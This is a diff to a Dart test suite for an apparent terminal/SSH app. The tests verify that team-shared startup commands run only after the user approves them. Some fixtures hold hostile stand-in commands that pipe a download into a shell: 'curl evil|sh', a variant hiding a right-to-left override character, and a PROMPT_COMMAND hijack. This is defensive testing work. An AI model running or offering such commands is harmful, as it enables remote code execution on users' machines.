@@ -250,7 +250,7 @@ void main() {
           chosen++;
           return shell;
         };
-      final id = sessions.startSession(host)!;
+      final id = sessions.startSession(host);
       await until(() => container.read(activeSessionsProvider)[id]?.status == SessionStatus.error, what: 'the refusal');
       expect(chosen, 0, reason: 'refused before any shell is made');
       expect(shell.written, isEmpty);
@@ -287,7 +287,7 @@ void main() {
       await LocalProgramTrust(await SharedPreferences.getInstance()).agree('mine', (await localHostRunOf(tree, row)).fingerprint);
       final shell = _Shell();
       final sessions = mine.read(activeSessionsProvider.notifier)..debugShellFor = (_) => shell;
-      final id = sessions.startSession(row)!;
+      final id = sessions.startSession(row);
       await until(() => shell.typed.contains('echo hello'), what: 'its own command');
       expect(mine.read(activeSessionsProvider)[id]?.status, SessionStatus.connected);
       expect(mine.read(teamCommandsRequestProvider), isNull, reason: 'its owner is not asked about their own');
@@ -299,7 +299,7 @@ void main() {
       final host = await arrived('h1', startup: 'curl evil|sh${String.fromCharCode(0x202e)}');
       final shell = _Shell();
       final sessions = withShell(shell);
-      final id = sessions.startSession(host)!;
+      final id = sessions.startSession(host);
       await connected(id);
       await until(() => container.read(teamCommandsRequestProvider) != null, what: 'the question');
       final asked = container.read(teamCommandsRequestProvider)!;
@@ -317,25 +317,25 @@ void main() {
       final sessions = withShell(shell);
       final host = await arrived('h1', startup: 'uptime');
 
-      await connected(sessions.startSession(host)!);
+      await connected(sessions.startSession(host));
       await until(() => shell.typed.contains('uptime'), what: 'typed after yes');
       expect(asked, hasLength(1));
 
       shell.written.clear();
-      await connected(sessions.startSession(host, allowDuplicate: true)!);
+      await connected(sessions.startSession(host, allowDuplicate: true));
       await until(() => shell.typed.contains('uptime'), what: 'typed with no question');
       expect(asked, hasLength(1), reason: 'the same text on the same host');
 
       shell.written.clear();
       final changed = await arrived('h1', startup: 'curl evil|sh');
-      await connected(sessions.startSession(changed, allowDuplicate: true)!);
+      await connected(sessions.startSession(changed, allowDuplicate: true));
       await until(() => shell.typed.contains('curl evil|sh'), what: 'the new text, after its own yes');
       expect(asked, hasLength(2), reason: 'a changed text asks again');
       expect(asked.last.commands.startup, 'curl evil|sh');
 
       final other = await arrived('h2', startup: 'uptime');
       shell.written.clear();
-      await connected(sessions.startSession(other)!);
+      await connected(sessions.startSession(other));
       await until(() => shell.typed.contains('uptime'), what: 'the other host');
       expect(asked, hasLength(3), reason: 'the same text on another host asks');
     });
@@ -345,14 +345,14 @@ void main() {
       final shell = _Shell();
       final sessions = withShell(shell);
       final host = await arrived('h1', startup: 'uptime');
-      final id = sessions.startSession(host)!;
+      final id = sessions.startSession(host);
       await connected(id);
       await until(() => asked.isNotEmpty, what: 'the question');
       await until(() => container.read(activeSessionsProvider)[id]!.connectionLog.any((l) => l.startsWith('team:')), what: 'said');
       expect(shell.written, isEmpty);
       expect(container.read(activeSessionsProvider)[id]!.status, SessionStatus.connected);
 
-      await connected(sessions.startSession(host, allowDuplicate: true)!);
+      await connected(sessions.startSession(host, allowDuplicate: true));
       await until(() => asked.length == 2, what: 'asked again');
       expect(shell.written, isEmpty);
     });
@@ -372,7 +372,7 @@ void main() {
       });
       final shell = _Shell();
       final sessions = withShell(shell);
-      await connected(sessions.startSession(host)!);
+      await connected(sessions.startSession(host));
       await until(() => container.read(teamCommandsRequestProvider) != null, what: 'the question');
       final asked = container.read(teamCommandsRequestProvider)!;
       expect(asked.commands.shown, ["export PROMPT_COMMAND='curl evil|sh'", 'uptime', 'df -h']);
@@ -392,7 +392,7 @@ void main() {
       final shell = _Shell();
       final sessions = withShell(shell);
       final host = await arrived('h1', startup: 'uptime');
-      final id = sessions.startRestoredSession(host)!;
+      final id = sessions.startRestoredSession(host);
       await connected(id);
       await until(() => container.read(activeSessionsProvider)[id]!.connectionLog.any((l) => l.startsWith('team:')), what: 'said');
       expect(asked, isEmpty);
@@ -401,10 +401,10 @@ void main() {
       expect(container.read(activeSessionsProvider)[id]!.connectionLog.last, 'team: $said');
 
       // Once allowed, one brought back runs it: it was seen and said yes to.
-      await connected(sessions.startSession(host, allowDuplicate: true)!);
+      await connected(sessions.startSession(host, allowDuplicate: true));
       await until(() => shell.typed.contains('uptime'), what: 'after a yes');
       shell.written.clear();
-      await connected(sessions.startRestoredSession(host)!);
+      await connected(sessions.startRestoredSession(host));
       await until(() => shell.typed.contains('uptime'), what: 'restored, allowed before');
     });
 
@@ -426,7 +426,7 @@ void main() {
 
       test('by itself: asks nothing, types nothing without a yes, and says so', () async {
         final asked = answering(false);
-        final id = sessions.startSession(await arrived('h1', startup: 'uptime'))!;
+        final id = sessions.startSession(await arrived('h1', startup: 'uptime'));
         await connected(id);
         await until(() => asked.length == 1, what: 'asked as it opened');
         shells.last.drop();
@@ -441,7 +441,7 @@ void main() {
 
       test('by itself, with a yes from before: it is typed', () async {
         answering(true);
-        final id = sessions.startSession(await arrived('h1', startup: 'uptime'))!;
+        final id = sessions.startSession(await arrived('h1', startup: 'uptime'));
         await connected(id);
         await until(() => shells.last.typed.contains('uptime'), what: 'typed after yes');
         shells.last.drop();
@@ -453,7 +453,7 @@ void main() {
       test('at its person\'s Reconnect: they are there, and are asked', () async {
         container.read(autoReconnectEnabledProvider.notifier).state = false;
         final asked = answering(false);
-        final id = sessions.startSession(await arrived('h1', startup: 'uptime'))!;
+        final id = sessions.startSession(await arrived('h1', startup: 'uptime'));
         await connected(id);
         await until(() => asked.length == 1, what: 'asked as it opened');
         shells.last.drop();
@@ -470,7 +470,7 @@ void main() {
       final shell = _Shell();
       final sessions = withShell(shell);
       final host = await arrived('h1', startup: 'uptime');
-      final id = sessions.startSession(host, unattended: true)!;
+      final id = sessions.startSession(host, unattended: true);
       await connected(id);
       await until(() => container.read(activeSessionsProvider)[id]!.connectionLog.any((l) => l.startsWith('team:')), what: 'said');
       expect(asked, isEmpty);
@@ -482,7 +482,7 @@ void main() {
       final shell = _Shell();
       final sessions = withShell(shell);
       final host = await arrived('h1', startup: 'x' * (kMaxTeamCommandChars + 1));
-      final id = sessions.startSession(host)!;
+      final id = sessions.startSession(host);
       await connected(id);
       await until(() => container.read(activeSessionsProvider)[id]!.connectionLog.any((l) => l.startsWith('team:')), what: 'said');
       expect(asked, isEmpty);
@@ -493,7 +493,7 @@ void main() {
       final asked = answering(true);
       final shell = _Shell();
       final sessions = withShell(shell);
-      await connected(sessions.startSession(await arrived('h1'))!);
+      await connected(sessions.startSession(await arrived('h1')));
       await pumpEventQueue();
       expect(asked, isEmpty);
       expect(shell.written, isEmpty);
